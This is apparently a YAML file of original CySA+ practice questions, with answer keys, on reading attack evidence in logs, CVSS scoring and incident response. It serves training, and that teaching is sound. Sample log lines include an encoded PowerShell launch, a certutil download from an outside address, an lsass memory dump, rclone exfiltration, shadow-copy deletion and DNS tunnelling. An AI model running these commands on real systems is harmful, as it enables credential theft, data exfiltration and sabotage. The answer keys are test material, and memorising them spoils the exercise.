@@ -1,0 +1,345 @@
+# CompTIA CySA+ CS0-004 - hands-on questions (the exam's performance-based questions).
+# Original content written against the public exam objectives. No real exam items.
+# Types: lines, table, match (docs/ACADEMY_CONTENT.md, "Hands-on questions"). Each item names the domain it
+# counts toward in a mock exam, spread by the blueprint's weights (34 / 26 / 24 / 16):
+#   1  1.2 indicators in firewall, process, DNS, Windows Security and packet logs; 1.3 tcpdump   cy-h-01 to 06
+#   2  2.1 scan methods; 2.2 Nmap and the assessment tools; 2.3 CVSS 4.0 and prioritisation     cy-h-07 to 11
+#   3  3.1 Kill Chain and ATT&CK; 3.2 the response phases; 3.3 correlating a timeline           cy-h-12 to 15
+#   4  4.1 inhibitors to remediation; 4.2 communication plan, KPIs                              cy-h-16 to 18
+# ATT&CK tactics are those of Enterprise v19 and later; the techniques asked belong to one tactic only,
+# so the split of Defense Evasion (v19) changes none of the answers. CVSS is version 4.0.
+# A typed command line (cli) is left out on purpose: an analyst's commands (grep, awk, Get-WinEvent, nmap)
+# have too many equally right spellings to list as exact forms.
+# Addresses are from the documentation ranges (RFC 5737) or private space; names from
+# example.com / example.net / example.org (reserved for documentation).
+part_of: cysa-plus
+units:
+  - id: cy-h
+    title: "Hands-on practice"
+    domain: "1"
+    goal: "I can pick the lines that matter out of firewall, process, Windows, DNS, packet and scanner output, score and rank vulnerabilities, place response actions and attacker steps in their frameworks, and work out the SOC's numbers."
+    notes: |
+      The exam opens with a few **performance-based questions**, and for an analyst most of them are evidence: a log to read, a table of findings to rank, actions to place. Here they are **hands-on** questions, one card each.
+
+      - **Every part must be right.** A missed line, an extra one or one wrong cell makes the answer wrong.
+      - **Look for the pattern, not the scary word.** Beaconing is the same peer at the same interval with the same size. A scan is one source touching port after port. Tunnelling is long, random-looking names under one domain.
+      - **Ask what the parent process is.** Word starting PowerShell is wrong; Explorer starting Chrome is not.
+      - **Know normal.** svchost under services.exe, a failed WPAD lookup, a gratuitous ARP, an admin's work inside an approved change: everyday lines put there to be passed over.
+      - **Apply the rule you are given.** A policy, a definition or a CVSS value decides the answer; the task states it.
+
+      After you check, every part is marked, with what was expected.
+    items:
+      - id: cy-h-01
+        type: lines
+        domain: "1"
+        q: "A firewall log for the workstation 10.1.4.23 is below. Which FOUR lines show it beaconing to a command-and-control server?"
+        lines:
+          - "2026-06-11 09:00:03 ALLOW TCP 10.1.4.23:51540 -> 203.0.113.77:443 sent=1236 recv=5118"
+          - "2026-06-11 09:00:41 ALLOW TCP 10.1.4.23:51552 -> 198.51.100.20:443 sent=2214 recv=88412"
+          - "2026-06-11 09:05:03 ALLOW TCP 10.1.4.23:51577 -> 203.0.113.77:443 sent=1236 recv=5118"
+          - "2026-06-11 09:06:18 ALLOW UDP 10.1.4.23:53122 -> 10.1.0.10:53 sent=74 recv=90"
+          - "2026-06-11 09:07:55 ALLOW TCP 10.1.4.23:51590 -> 192.0.2.80:443 sent=4873 recv=40112"
+          - "2026-06-11 09:10:03 ALLOW TCP 10.1.4.23:51611 -> 203.0.113.77:443 sent=1236 recv=5118"
+          - "2026-06-11 09:12:30 ALLOW TCP 10.1.4.23:51630 -> 198.51.100.20:443 sent=1877 recv=61203"
+          - "2026-06-11 09:15:03 ALLOW TCP 10.1.4.23:51649 -> 203.0.113.77:443 sent=1236 recv=5118"
+          - "2026-06-11 09:16:44 ALLOW TCP 10.1.4.23:51660 -> 10.1.0.20:445 sent=2311 recv=1688"
+        answers: [0, 2, 5, 7]
+        pick: 4
+        why: "Beaconing is malware checking in with its controller on a timer. Lines 1, 3, 6 and 8 go to the same outside address, 203.0.113.77, exactly five minutes apart, each sending 1,236 bytes and receiving 5,118: a program, not a person. The other outside connections vary in size and timing, as browsing does, and the DNS and SMB traffic stays inside the network."
+
+      - id: cy-h-02
+        type: lines
+        domain: "1"
+        q: "The perimeter firewall logged the lines below within one second. Which FOUR lines belong to a port scan of the web server 203.0.113.80?"
+        lines:
+          - "Jul 02 14:22:10.101 DENY TCP 198.51.100.66:61001 -> 203.0.113.80:21 flags=S"
+          - "Jul 02 14:22:10.103 DENY TCP 198.51.100.66:61001 -> 203.0.113.80:22 flags=S"
+          - "Jul 02 14:22:10.104 ALLOW TCP 192.0.2.15:50433 -> 203.0.113.80:443 flags=S"
+          - "Jul 02 14:22:10.106 DENY TCP 198.51.100.66:61001 -> 203.0.113.80:23 flags=S"
+          - "Jul 02 14:22:10.108 DENY TCP 198.51.100.66:61001 -> 203.0.113.80:25 flags=S"
+          - "Jul 02 14:22:10.250 ALLOW TCP 192.0.2.15:50433 -> 203.0.113.80:443 flags=A"
+          - "Jul 02 14:22:10.611 ALLOW UDP 203.0.113.80:123 -> 192.0.2.123:123"
+          - "Jul 02 14:22:10.902 ALLOW TCP 192.0.2.44:50871 -> 203.0.113.80:443 flags=S"
+        answers: [0, 1, 3, 4]
+        pick: 4
+        why: "A SYN scan sends one SYN to port after port and never completes a handshake. Lines 1, 2, 4 and 5 come from one address and source port, 198.51.100.66:61001, to ports 21, 22, 23 and 25 within seven milliseconds. The rest is ordinary: clients opening HTTPS connections (a SYN, then an ACK on the same connection) and the server's own NTP traffic."
+
+      - id: cy-h-03
+        type: lines
+        domain: "1"
+        q: "Process creation events (Sysmon event ID 1) from a finance PC are below; the long encoded argument is cut short. Which TWO lines show the attack?"
+        lines:
+          - 'Event 1 08:41:15 ParentImage=C:\Windows\System32\services.exe Image=C:\Windows\System32\svchost.exe CommandLine=C:\Windows\system32\svchost.exe -k netsvcs -p'
+          - 'Event 1 08:52:40 ParentImage=C:\Windows\explorer.exe Image=C:\Program Files\Google\Chrome\Application\chrome.exe CommandLine="C:\Program Files\Google\Chrome\Application\chrome.exe"'
+          - 'Event 1 08:58:09 ParentImage=C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe CommandLine=powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A…'
+          - 'Event 1 08:58:11 ParentImage=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe Image=C:\Windows\System32\certutil.exe CommandLine=certutil.exe -urlcache -split -f http://203.0.113.9/u.bin C:\Users\Public\u.exe'
+          - 'Event 1 09:04:47 ParentImage=C:\Windows\explorer.exe Image=C:\Windows\System32\notepad.exe CommandLine="C:\Windows\system32\NOTEPAD.EXE" C:\Users\jlee\Desktop\todo.txt'
+          - 'Event 1 09:06:02 ParentImage=C:\Windows\explorer.exe Image=C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE CommandLine="C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE" "C:\Users\jlee\Documents\Budget.xlsx"'
+        answers: [2, 3]
+        pick: 2
+        why: "Word has no reason to start PowerShell. Line 3 does, with no profile (-nop), a hidden window (-w hidden) and its script Base64-encoded (-enc) so it cannot be read at a glance: decoded, it begins IEX (New-: Invoke-Expression, which runs as code whatever text follows, typically a script just downloaded. That is a macro at work. Line 4 is that PowerShell using certutil, a signed Windows tool, to download a file from an outside address and save it as an .exe, a living-off-the-land technique. svchost under services.exe and Chrome, Notepad and Excel under Explorer are normal."
+
+      - id: cy-h-04
+        type: lines
+        domain: "1"
+        q: "Queries logged by the internal DNS resolver are below. Which THREE lines suggest data is being smuggled out through DNS?"
+        lines:
+          - "10:02:11 client=10.2.7.31 query=www.example.com type=A rcode=NOERROR"
+          - "10:02:12 client=10.2.7.48 query=nbswy3dpebthe33nebtgs3tbnzrwk.cdn-sync.example.net type=TXT rcode=NOERROR"
+          - "10:02:12 client=10.2.7.48 query=giydenrnga3ca4dbpfzg63dmfzrxg5q.cdn-sync.example.net type=TXT rcode=NOERROR"
+          - "10:02:13 client=10.2.7.31 query=example.com type=MX rcode=NOERROR"
+          - "10:02:13 client=10.2.7.48 query=mvwxa3dppfswkx3jmqwg4ylnmuwhgylmmfzhs.cdn-sync.example.net type=TXT rcode=NOERROR"
+          - "10:02:20 client=10.2.7.55 query=wpad.corp.example.com type=A rcode=NXDOMAIN"
+          - "10:02:31 client=10.2.7.31 query=_ldap._tcp.dc._msdcs.corp.example.com type=SRV rcode=NOERROR"
+        answers: [1, 2, 4]
+        pick: 3
+        why: "DNS tunnelling packs data into the names it looks up, one label at a time, and takes answers back in TXT records. Lines 2, 3 and 5 are one host asking one outside domain for long random-looking names in TXT queries, three in two seconds; the labels are Base32, and decoded they read hello from finance, 2026-06 payroll.csv and employee_id,name,salary. A failed WPAD lookup, an MX lookup and an SRV lookup for the domain controllers are what clients do every day."
+
+      - id: cy-h-05
+        type: lines
+        domain: "1"
+        q: "At 02:14 the SIEM flagged an RDP logon to the file server FS02 from the workstation WS-114 (10.40.1.114), which never uses RDP. Below is the SIEM's search of the Security events FS02 forwarded around that time. Which FOUR lines record changes the intruder made to FS02?"
+        lines:
+          - "Nov 24 02:10:31 FS02 4624 An account was successfully logged on | Logon Type 5 | Account SYSTEM | Process services.exe"
+          - "Nov 24 02:13:58 FS02 4625 An account failed to log on | Logon Type 3 | Account CORP\\mpatel | Source 10.40.2.31 | Unknown user name or bad password"
+          - "Nov 24 02:14:09 FS02 4624 An account was successfully logged on | Logon Type 10 | Account CORP\\jlewis | Source 10.40.1.114"
+          - "Nov 24 02:14:09 FS02 4672 Special privileges assigned to new logon | Account CORP\\jlewis | SeBackupPrivilege SeDebugPrivilege SeTakeOwnershipPrivilege"
+          - "Nov 24 02:16:47 FS02 4720 A user account was created | New account FS02\\svc_bkup | Subject CORP\\jlewis"
+          - "Nov 24 02:16:50 FS02 4732 A member was added to a security-enabled local group | Group Administrators | Member FS02\\svc_bkup | Subject CORP\\jlewis"
+          - "Nov 24 02:18:02 FS02 5140 A network share object was accessed | Share \\\\*\\Finance | Account CORP\\mpatel | Source 10.40.2.31"
+          - "Nov 24 02:19:33 FS02 4698 A scheduled task was created | Task \\Microsoft\\Windows\\Maintenance\\SvcCheck | Subject CORP\\jlewis"
+          - "Nov 24 02:21:15 FS02 1102 The audit log was cleared | Subject CORP\\jlewis"
+          - "Nov 24 02:21:40 FS02 4634 An account was logged off | Logon Type 10 | Account CORP\\jlewis"
+        answers: [4, 5, 7, 8]
+        pick: 4
+        why: "After the RDP logon (line 3, Logon Type 10: the intruder's, but not a change), CORP\\jlewis created a local account (line 5, 4720), put it in the local Administrators group (line 6, 4732), created a scheduled task in a folder where Windows keeps its own tasks (line 8, 4698) and cleared the Security log (line 9, 1102). The SIEM still has the earlier events because FS02 forwarded them as they happened. Line 4 (4672) lists the rights the logon was given; it changes nothing. The service logon, mpatel's mistyped password and later share access, and the logoff are routine."
+
+      - id: cy-h-06
+        type: lines
+        domain: "1"
+        q: "A user on VLAN 30 (10.30.0.0/24, gateway 10.30.0.1) says web pages load slowly and show certificate warnings. tcpdump -n -e on the VLAN's mirror port captured the frames below; the user's PC is 10.30.0.57. Which THREE lines are the attack?"
+        lines:
+          - "09:14:01.902117 3c:52:82:11:22:33 > ff:ff:ff:ff:ff:ff, ethertype ARP (0x0806), length 60: Request who-has 10.30.0.1 tell 10.30.0.57, length 46"
+          - "09:14:01.902544 00:1a:2b:3c:4d:5e > 3c:52:82:11:22:33, ethertype ARP (0x0806), length 60: Reply 10.30.0.1 is-at 00:1a:2b:3c:4d:5e, length 46"
+          - "09:14:02.400730 08:00:27:9f:31:c2 > 3c:52:82:11:22:33, ethertype ARP (0x0806), length 60: Reply 10.30.0.1 is-at 08:00:27:9f:31:c2, length 46"
+          - "09:14:02.771093 a4:bb:6d:40:12:9e > ff:ff:ff:ff:ff:ff, ethertype ARP (0x0806), length 60: Request who-has 10.30.0.88 tell 10.30.0.88, length 46"
+          - "09:14:04.400918 08:00:27:9f:31:c2 > 3c:52:82:11:22:33, ethertype ARP (0x0806), length 60: Reply 10.30.0.1 is-at 08:00:27:9f:31:c2, length 46"
+          - "09:14:05.118440 3c:52:82:11:22:33 > ff:ff:ff:ff:ff:ff, ethertype ARP (0x0806), length 60: Request who-has 10.30.0.20 tell 10.30.0.57, length 46"
+          - "09:14:05.118702 f8:75:a4:0e:77:01 > 3c:52:82:11:22:33, ethertype ARP (0x0806), length 60: Reply 10.30.0.20 is-at f8:75:a4:0e:77:01, length 46"
+          - "09:14:06.401102 08:00:27:9f:31:c2 > 3c:52:82:11:22:33, ethertype ARP (0x0806), length 60: Reply 10.30.0.1 is-at 08:00:27:9f:31:c2, length 46"
+          - "09:14:07.020551 00:1a:2b:3c:4d:5e > ff:ff:ff:ff:ff:ff, ethertype ARP (0x0806), length 60: Request who-has 10.30.0.64 tell 10.30.0.1, length 46"
+        answers: [2, 4, 7]
+        pick: 3
+        why: "The PC asked for the gateway (line 1) and the gateway answered from 00:1a:2b:3c:4d:5e (line 2). Lines 3, 5 and 8 are a second machine, 08:00:27:9f:31:c2, sending replies nobody asked for, every two seconds, each claiming the gateway's address, so that the PC sends its traffic for the gateway there instead: ARP poisoning, an on-path attack, which is why pages are slow and certificates fail. 08:00:27 is the prefix of VirtualBox's virtual network cards: a virtual machine plugged in on someone's laptop, a rogue device. Line 4 is a gratuitous ARP, a host announcing its own address; lines 6, 7 and 9 are ordinary requests and replies."
+
+      - id: cy-h-07
+        type: table
+        domain: "2"
+        q: "Score four flaws with the CVSS 4.0 exploitability metrics. Attack Complexity is Low for all four, so it is left out. For each flaw choose Attack Vector (AV), Attack Requirements (AT), Privileges Required (PR) and User Interaction (UI)."
+        cols: [Flaw, AV, AT, PR, UI]
+        rows:
+          - ["Wi-Fi driver: frames from anyone in radio range run code in the kernel; no login, nobody does anything",
+             {ans: "Adjacent", from: ["Network", "Adjacent", "Local", "Physical"]}, {ans: "None", from: ["None", "Present"]},
+             {ans: "None", from: ["None", "Low", "High"]}, {ans: "None", from: ["None", "Passive", "Active"]}]
+          - ["Help-desk app: an agent with the standard role posts a note whose script runs when another agent opens the ticket",
+             {ans: "Network", from: ["Network", "Adjacent", "Local", "Physical"]}, {ans: "None", from: ["None", "Present"]},
+             {ans: "Low", from: ["None", "Low", "High"]}, {ans: "Passive", from: ["None", "Passive", "Active"]}]
+          - ["Kernel: a standard user at the console runs a program that becomes root, but only if it wins a race",
+             {ans: "Local", from: ["Network", "Adjacent", "Local", "Physical"]}, {ans: "Present", from: ["None", "Present"]},
+             {ans: "Low", from: ["None", "Low", "High"]}, {ans: "None", from: ["None", "Passive", "Active"]}]
+          - ["CAD program: runs only if the user imports the attacker's file through File > Import and accepts a macro warning",
+             {ans: "Local", from: ["Network", "Adjacent", "Local", "Physical"]}, {ans: "None", from: ["None", "Present"]},
+             {ans: "None", from: ["None", "Low", "High"]}, {ans: "Active", from: ["None", "Passive", "Active"]}]
+        why: "Wi-Fi, like Bluetooth, is an adjacent attack vector (the attacker must be within range), and nothing else is needed. The note needs an ordinary agent account (PR Low) and runs when another agent simply opens the ticket: CVSS 4.0 calls that Passive interaction, as it does for most stored cross-site scripting. The kernel flaw needs a console login with a standard account (AV Local, PR Low), and winning a race is a condition of the attack outside the attacker's control: Attack Requirements Present. The CAD file works only when the user imports it in a specific way and accepts a warning, which is Active interaction; because it relies on the user opening it locally the vector is Local, and the attacker needs no privileges on the PC."
+
+      - id: cy-h-08
+        type: table
+        domain: "2"
+        q: "The remediation policy is applied in this order. (1) A finding that a credentialed check proves untrue is closed as a false positive. (2) A system that may not be changed gets a documented exception with compensating controls. (3) A flaw that is known to be exploited AND is on an internet-facing system is fixed within 24 hours. (4) Any other flaw scored 7.0 or higher is fixed within 14 days. (5) Everything else is fixed within 30 days. Choose the action for each finding."
+        cols: [Finding, CVSS, Known exploited, Exposure, Action]
+        rows:
+          - ["Authentication bypass in the VPN gateway", "9.8", "Yes", "Internet-facing",
+             {ans: "Within 24 hours", from: ["Within 24 hours", "Within 14 days", "Within 30 days", "Exception with compensating controls", "Close as a false positive"]}]
+          - ["Remote code execution in the print server's spooler", "8.8", "Yes", "Internal only",
+             {ans: "Within 14 days", from: ["Within 24 hours", "Within 14 days", "Within 30 days", "Exception with compensating controls", "Close as a false positive"]}]
+          - ["SQL injection in the public web shop's search page", "8.6", "No", "Internet-facing",
+             {ans: "Within 14 days", from: ["Within 24 hours", "Within 14 days", "Within 30 days", "Exception with compensating controls", "Close as a false positive"]}]
+          - ["SMBv1 on the MRI scanner's workstation; the maker's certification forbids any change", "8.1", "Yes", "Clinical VLAN",
+             {ans: "Exception with compensating controls", from: ["Within 24 hours", "Within 14 days", "Within 30 days", "Exception with compensating controls", "Close as a false positive"]}]
+          - ["OpenSSL flaw reported from a version banner; a credentialed check shows the fixed package installed", "7.5", "No", "Internal only",
+             {ans: "Close as a false positive", from: ["Within 24 hours", "Within 14 days", "Within 30 days", "Exception with compensating controls", "Close as a false positive"]}]
+          - ["Reflected cross-site scripting in the intranet wiki", "6.1", "No", "Internal only",
+             {ans: "Within 30 days", from: ["Within 24 hours", "Within 14 days", "Within 30 days", "Exception with compensating controls", "Close as a false positive"]}]
+        why: "Only the VPN gateway is both known to be exploited and internet-facing: 24 hours. The print spooler is exploited in the wild but internal, and the web shop is internet-facing but not known to be exploited, so neither meets rule 3; both score 7.0 or more: 14 days. The MRI workstation may not be changed, and rule 2 comes before rule 3, so it gets an exception with compensating controls (isolate it, allow only the traffic it needs, watch it). The OpenSSL finding came from a banner, and the credentialed check proves the fix is installed: a false positive, whatever its score. The wiki's 6.1 falls to rule 5: 30 days."
+
+      - id: cy-h-09
+        type: lines
+        domain: "2"
+        q: "The change record for the internet-facing web server www.example.com allows only HTTP (which redirects to HTTPS) and HTTPS from the internet. An external scan with nmap -sV returned the output below. Which TWO lines show a service that anyone on the internet can reach but the change record does not allow?"
+        lines:
+          - "Nmap scan report for www.example.com (203.0.113.25)"
+          - "Host is up (0.018s latency)."
+          - "Not shown: 995 filtered tcp ports (no-response)"
+          - "PORT     STATE  SERVICE  VERSION"
+          - "22/tcp   closed ssh"
+          - "80/tcp   open   http     nginx 1.26.2"
+          - "443/tcp  open   ssl/http nginx 1.26.2"
+          - "3306/tcp open   mysql    MySQL 8.0.39"
+          - "8443/tcp open   ssl/http Apache Tomcat 10.1.28"
+          - "Service detection performed. Please report any incorrect results to the Nmap project."
+          - "Nmap done: 1 IP address (1 host up) scanned in 14.62 seconds"
+        answers: [7, 8]
+        pick: 2
+        why: "Lines 8 and 9: MySQL on 3306 and a Tomcat server on 8443 answer anyone on the internet, and the change record allows neither (a database and an application server's admin port should never face the internet). Lines 6 and 7, HTTP and HTTPS, are allowed. Line 5, 22/tcp closed, means the probe got a reset back because nothing listens there: no service is exposed, although the firewall lets probes to that port through instead of dropping them. The 995 filtered ports got no answer at all."
+
+      - id: cy-h-10
+        type: match
+        domain: "2"
+        q: "Match each task of a vulnerability assessment to the tool built for it."
+        pairs:
+          - ["Scan a container image for packages with known CVEs before it is pushed to the registry", "Trivy"]
+          - ["Intercept a login request in the browser, change a hidden field and send it on", "Burp Suite"]
+          - ["Test a web server from the command line for thousands of known dangerous files and outdated server versions", "Nikto"]
+          - ["Draw the links between a target's domains, staff and e-mail addresses as a graph", "Maltego"]
+          - ["Run a public exploit against a host to prove that a scanner's finding is real", "Metasploit Framework"]
+          - ["Check all 65,535 TCP ports of one host and name the service and version behind each open one", "Nmap"]
+          - ["Run one small, scripted test of a single ATT&CK technique to see whether the EDR raises an alert", "Atomic Red Team"]
+          - ["From one scanner, log in to 300 Linux servers over SSH and list their missing patches, with open-source software", "OpenVAS"]
+        decoys: ["Angry IP Scanner", "ScoutSuite"]
+        why: "Trivy scans container images (and their packages) for known CVEs. Burp Suite is the intercepting proxy for testing web applications by hand. Nikto checks a web server against its database of dangerous files and outdated versions. Maltego draws the relationships it finds as a graph. Metasploit runs exploits to prove a flaw. Nmap scans every port and, with -sV, identifies versions. Atomic Red Team is a library of small tests, one per ATT&CK technique. OpenVAS is the open-source vulnerability scanner, credentialed or not. Angry IP Scanner only finds live hosts and open ports, without versions, and ScoutSuite audits the settings of cloud accounts through the providers' APIs, which no task here asks for."
+
+      - id: cy-h-11
+        type: match
+        domain: "2"
+        q: "Match each need to the kind of vulnerability scan that fits it best. A kind of scan may fit more than one need."
+        pairs:
+          - ["Laptops that are rarely on the office network must still be checked every day", "Agent-based scan"]
+          - ["Home-office PCs that never connect to the VPN need the same daily check", "Agent-based scan"]
+          - ["A plant network where active probes have crashed controllers before", "Passive scan"]
+          - ["Find missing patches on Windows servers by logging in and reading their installed updates", "Credentialed scan"]
+          - ["See the perimeter exactly as an attacker on the internet sees it", "External scan"]
+          - ["List every live host, its operating system and its open ports on a subnet the company has just taken over", "Discovery scan"]
+          - ["Show auditors that each server's settings meet the CIS Benchmark for its operating system", "Security baseline scan"]
+        why: "An agent on the device scans it and reports wherever it is, so machines that are never on the company network are still covered. Where active probes are dangerous, as on fragile OT controllers, a passive scan reads the traffic instead. Logging in lets a credentialed scan read installed updates rather than guess from banners. An external scan from the internet shows what an attacker there sees. A discovery scan maps hosts, operating systems and ports before anything else is planned. Checking settings against a CIS Benchmark is security baseline scanning."
+
+      - id: cy-h-12
+        type: table
+        domain: "3"
+        q: "During one phishing incident the team did the eight things below. Choose the phase of the incident response process each belongs to, as CS0-004 lists the phases."
+        cols: [Action, Phase]
+        rows:
+          - ["Wrote the phishing playbook and ran a tabletop exercise on it, months before", {ans: "Preparation", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+          - ["The SIEM raised an alert: a mailbox rule forwarding all of a user's mail to an outside address", {ans: "Detection", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+          - ["Correlated mail, proxy and sign-in logs to find which other users clicked the link, and when", {ans: "Analysis", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+          - ["Disabled the compromised account and revoked its sign-in sessions", {ans: "Containment", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+          - ["Blocked the phishing site's domain at the proxy and the mail gateway", {ans: "Containment", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+          - ["Deleted the forwarding rule and the OAuth app the attacker had added to the tenant", {ans: "Eradication", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+          - ["Gave the account back with a new password and MFA, and watched its sign-ins closely for two weeks", {ans: "Recovery", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+          - ["Held the lessons-learned meeting and assigned the corrective actions from the root cause analysis", {ans: "Post-incident", from: ["Preparation", "Detection", "Analysis", "Containment", "Eradication", "Recovery", "Post-incident"]}]
+        why: "Playbooks and exercises come before any incident: preparation. An alert firing is detection; working out the scope from several logs is analysis. Disabling the account and blocking the domain stop the attacker and the spread without yet removing anything: containment. Deleting what the attacker left behind (the rule, the OAuth app) is eradication. Returning the account to use and watching it is recovery, and the lessons learned and corrective actions are post-incident."
+
+      - id: cy-h-13
+        type: lines
+        domain: "3"
+        q: "The SIEM search below covers the morning a finance user, rkeane on WS-221 (10.40.3.221), opened a phishing attachment. On WS-221, PID 664 is lsass.exe. Change CHG-4471 (09:00 to 11:00) lets the administrator aokafor patch FS01 from the jump host JMP01 (10.50.0.10) with RDP and PsExec, and the backup server BKP01 (10.50.0.20) runs its jobs as svc_backup. Which FOUR lines are the intruder's?"
+        lines:
+          - '09:05:12 edr WS-221 parent=explorer.exe image=EXCEL.EXE cmd="C:\Users\rkeane\Documents\Q3 budget.xlsx"'
+          - '09:13:05 edr WS-221 parent=explorer.exe image=wscript.exe cmd="C:\Users\rkeane\Downloads\invoice_8831.js"'
+          - '09:20:11 wineventlog FS01 4624 logon_type=10 user=CORP\aokafor src=10.50.0.10'
+          - '09:31:57 edr WS-221 parent=wscript.exe image=rundll32.exe cmd="C:\Windows\System32\comsvcs.dll, MiniDump 664 C:\Users\Public\d.bin full"'
+          - '09:40:02 wineventlog DC01 4769 user=svc_backup service=FS01$ src=10.50.0.20'
+          - '09:44:19 wineventlog DB02 4624 logon_type=3 user=CORP\sqladmin src=10.40.3.221'
+          - '09:44:25 edr DB02 parent=services.exe image=PSEXESVC.exe'
+          - '10:01:58 wineventlog FS01 4624 logon_type=3 user=CORP\aokafor src=10.50.0.10'
+          - '10:02:03 edr FS01 parent=services.exe image=PSEXESVC.exe'
+          - '10:14:52 edr WS-221 parent=explorer.exe image=OUTLOOK.EXE cmd="C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE"'
+        answers: [1, 3, 5, 6]
+        pick: 4
+        why: "Line 2: wscript.exe running a .js file from Downloads is the attachment: a script, not a document. Line 4: that script starts rundll32 with comsvcs.dll's MiniDump to dump PID 664, lsass.exe, for the passwords in its memory. Line 6: twelve minutes later sqladmin, an administrator account, logs on to the database server over the network from rkeane's PC, which no administrator does from a finance workstation; line 7, six seconds later, is the PsExec service starting on DB02 for that logon. Lines 3, 8 and 9 are aokafor's RDP session and PsExec run on FS01 from JMP01, inside change CHG-4471: the same pair, a network logon and then the PsExec service, but by the right account from the right host. Excel, Outlook and the backup server's Kerberos ticket are routine."
+
+      - id: cy-h-14
+        type: match
+        domain: "3"
+        q: "An intrusion report lists the attacker's steps below. Match each to its stage of the Cyber Kill Chain."
+        pairs:
+          - ["Collected staff names and job titles from the company's website and a professional networking site", "Reconnaissance"]
+          - ["Built an invoice document whose macro installs a loader", "Weaponization"]
+          - ["E-mailed the document to the accounts-payable team", "Delivery"]
+          - ["The macro ran when a clerk clicked Enable Content", "Exploitation"]
+          - ["The loader created a service that starts it at every boot", "Installation"]
+          - ["It also set a scheduled task to start the loader, in case the service was removed", "Installation"]
+          - ["The implant asked a server for new instructions every ten minutes over HTTPS", "Command and control (C2)"]
+          - ["Copied the supplier database to a server outside the company", "Actions on objectives"]
+        why: "Reconnaissance gathers information before any contact. Weaponization builds the payload into something deliverable, here the document; delivery sends it. Exploitation is the moment the code runs on the victim, here when the macro is allowed. Installation gives the malware a lasting foothold, by a service or a scheduled task alike. The implant calling home for orders is command and control, and taking the data is the attacker's action on objectives."
+
+      - id: cy-h-15
+        type: match
+        domain: "3"
+        q: "EDR recorded the commands below during one intrusion. Match each to the ATT&CK Enterprise tactic it serves (v19 and later)."
+        pairs:
+          - ['WINWORD.EXE starts powershell.exe -nop -w hidden -enc SQBFAFgA...', "Execution"]
+          - ['rundll32.exe comsvcs.dll, MiniDump 664 d.bin full (PID 664 is lsass.exe)', "Credential Access"]
+          - ['net group "Domain Admins" /domain', "Discovery"]
+          - ['net user svc_upd Pa55w0rd!7 /add', "Persistence"]
+          - ['mstsc.exe /v:FS01, signing in with the stolen sqladmin password', "Lateral Movement"]
+          - ['rar.exe a -hpS3cr3t C:\ProgramData\q.rar D:\Finance\*', "Collection"]
+          - ['rclone.exe copy C:\ProgramData\q.rar store1:backup (a cloud storage account outside the company)', "Exfiltration"]
+          - ['vssadmin.exe delete shadows /all /quiet', "Impact"]
+        decoys: ["Privilege Escalation", "Command and Control"]
+        why: "A macro starting PowerShell runs the attacker's code: Execution. Dumping lsass.exe's memory is OS Credential Dumping: Credential Access. Listing the members of Domain Admins is Permission Groups Discovery (ATT&CK also gives it as an example of Account Discovery): Discovery either way. Creating a local account gives a way back in: Create Account, Persistence. Opening RDP to another server with stolen credentials is Remote Services: Lateral Movement. Packing the finance folder into a password-protected archive gathers it ready to take: Archive Collected Data, Collection. Copying the archive to outside cloud storage is Exfiltration Over Web Service. Deleting the shadow copies stops the victim from rolling files back: Inhibit System Recovery, Impact. Nothing here raises the intruder's rights or sets up a control channel."
+
+      - id: cy-h-16
+        type: match
+        domain: "4"
+        q: "Ransomware has exposed customer records. The communication plan gives each task below to one party. Match each task to the party it goes to."
+        pairs:
+          - ["Decide whether the contracts and the law require notification, and keep the investigation's findings privileged", "Legal team"]
+          - ["Draft the statement for the press and answer journalists' questions", "Public relations"]
+          - ["Receive the formal breach report that data protection law requires within 72 hours", "Regulatory reporting agency"]
+          - ["Receive the ransom note, the attackers' wallet address and the preserved evidence, to pursue the criminals", "Law enforcement"]
+          - ["Learn which of their personal data was exposed and what they should do now", "Customers"]
+          - ["Decide the company's position on the ransom and approve the outside forensics budget", "Senior leadership"]
+          - ["Take over the open tasks and the live containment work when the night shift ends", "The incoming shift, at handover"]
+        decoys: ["Suppliers"]
+        why: "Legal decides what the law and the contracts require and protects privilege. Public relations speaks to the press. The regulator receives the mandatory breach report, law enforcement the evidence of the crime, and customers the notice of what was exposed and what to do. Decisions on the ransom and the budget belong to senior leadership. The next shift takes over the live work at a handover. Suppliers have no task here."
+
+      - id: cy-h-17
+        type: table
+        domain: "4"
+        q: "Fill in the week's security operations dashboard from the exhibit. The team's definitions: false-positive rate = false positives out of all closed alerts; mean time to detect = from the attack beginning to its detection; mean time to respond = from detection to containment; mean time to remediate = from detection to remediation; phishing click rate = staff who clicked out of staff who received the e-mail."
+        exhibit:
+          - "Week 47, every alert closed"
+          - "  Alerts raised                     400"
+          - "  Closed as false positive          300"
+          - "  Closed as true positive           100   (grouped into the four incidents below)"
+          - ""
+          - "  Incident   Attack began   Detected    Contained   Remediated"
+          - "  INC-311    Mon 08:00      Mon 10:00   Mon 11:00   Tue 10:00"
+          - "  INC-312    Tue 22:00      Wed 04:00   Wed 06:00   Wed 16:00"
+          - "  INC-313    Thu 09:00      Thu 09:30   Thu 10:30   Thu 21:30"
+          - "  INC-314    Fri 13:00      Fri 15:30   Fri 16:30   Sat 03:30"
+          - ""
+          - "  Phishing test: sent to 1,200 staff; 90 clicked the link; 30 of them typed a password; 420 reported it"
+        cols: [KPI, Value]
+        rows:
+          - ["False-positive rate", {ans: "75%", from: ["25%", "33%", "75%", "300%"]}]
